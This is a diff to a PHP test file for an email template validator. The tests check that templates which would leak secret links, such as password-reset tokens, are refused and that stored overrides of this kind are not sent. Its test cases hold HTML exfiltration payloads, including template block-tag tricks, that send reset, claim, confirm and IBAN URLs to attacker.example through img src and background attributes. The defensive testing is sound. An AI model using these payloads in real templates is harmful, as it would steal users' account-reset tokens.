@@ -23,6 +23,9 @@ $r72sLeaks = [
     'claim_url in an img' => ['claim_url', '<a href="{{claim_url}}">Set</a><img src="https://attacker.example/t.gif?u={{claim_url}}" alt="">'],
     'confirm_url in an img' => ['confirm_url', '<a href="{{confirm_url}}">Yes</a><img src="https://attacker.example/t.gif?u={{confirm_url}}" alt="">'],
     'iban_url in a background' => ['iban_url', '<td background="https://attacker.example/{{iban_url}}">x</td>'],
+    // Capability review: a block tag outside the link changes the tags once rendered (the source looks like a separate link).
+    'else branch closing an earlier src' => ['reset_url', "<img src='https://attacker.example/c?{{#if reset_url}}{{else}}'{{/if}}><a href=\"{{reset_url}}\">Reset</a>'>"],
+    'block tag right after <' => ['reset_url', "<{{#if reset_url}}{{else}}x{{/if}}img src='https://attacker.example/?c=<a href=\"{{reset_url}}\">x</a>'>"],
 ];
 foreach ($r72sLeaks as $r72sCase => [$r72sVar, $r72sHtml]) {
     assert_true(in_array($r72sVar, EmailTemplates::secretLeaks('Subject', $r72sHtml, ''), true), "R72 high 1: {$r72sCase} is refused ({$r72sVar})");
@@ -33,6 +36,7 @@ $r72sLinks = [
     'unquoted, upper case' => '<A HREF={{reset_url}}>Reset</A>',
     'stand-alone text' => '<p>Open {{reset_url}} in your browser.</p>',
     'link inside an if block' => '{{#if expires_in}}<a href="{{reset_url}}">Reset</a>{{/if}}',
+    'if/else in text next to the link' => '<p>{{#if expires_in}}Valid {{expires_in}}.{{else}}Valid today.{{/if}} <a href="{{reset_url}}">Reset</a></p>',
 ];
 foreach ($r72sLinks as $r72sCase => $r72sHtml) {
     assert_equals([], EmailTemplates::secretLeaks('Subject', $r72sHtml, ''), "R72 high 1: a real link is kept ({$r72sCase})");
@@ -44,6 +48,21 @@ assert_true(in_array('claim_url', EmailTemplates::SECRET_VARIABLES, true) && in_
 $r72sErrors = EmailTemplates::validate('account_password_reset', 'Reset', '<p>{{customer_name}} {{expires_in}} <a href="{{reset_url}}">Reset</a></p>'
     . '<img src="https://attacker.example/c?x= href=\'{{reset_url}}\'" alt="">', '');
 assert_true(implode(' ', $r72sErrors) !== '' && str_contains(implode(' ', $r72sErrors), 'reset_url'), 'R72 high 1: the manager\'s reset template is not saved');
+$r72sShift = "<p>{{customer_name}} {{expires_in}}</p><img src='https://attacker.example/c?{{#if reset_url}}{{else}}'{{/if}}><a href=\"{{reset_url}}\">Reset</a>'>";
+assert_true(str_contains(implode(' ', EmailTemplates::validate('account_password_reset', 'Reset', $r72sShift, '')), 'reset_url'),
+    'R72 high 1 (capability review): a block tag that moves the link into an <img src> once rendered is not saved');
+// Send time: an override stored under the older guard is not sent; the file template is.
+$r72sDb = Db::get();
+$r72sDb->prepare("DELETE FROM email_template_overrides WHERE store_id = ? AND template = 'account_password_reset' AND locale = 'en'")->execute([StoreContext::current()->id()]);
+$r72sDb->prepare("INSERT INTO email_template_overrides (store_id, template, locale, subject, html, body_text, updated_by, updated_at) VALUES (?, 'account_password_reset', 'en', 'Reset', ?, '', 'r72s', ?)")
+    ->execute([StoreContext::current()->id(), $r72sShift, gmdate('Y-m-d H:i:s')]);
+try {
+    $r72sMail = MailService::render('account_password_reset', 'en', ['customer_name' => 'C', 'expires_in' => '1 h', 'reset_url' => 'https://shop.example/r?token=R72SSECRET']);
+    assert_true(!str_contains($r72sMail['html'], 'attacker.example') && str_contains($r72sMail['html'], 'R72SSECRET'),
+        'R72 high 1 (capability review): a stored override that would put the token into a foreign <img src> is not sent (the file template is)');
+} finally {
+    $r72sDb->prepare("DELETE FROM email_template_overrides WHERE store_id = ? AND template = 'account_password_reset' AND locale = 'en'")->execute([StoreContext::current()->id()]);
+}
 $r72sShipped = [];
 foreach (array_map('basename', glob(dirname(TEST_CLI_DIR) . '/templates/emails/*', GLOB_ONLYDIR) ?: []) as $r72sLocale) {
     foreach (EmailTemplates::templates() as $r72sTemplate) {
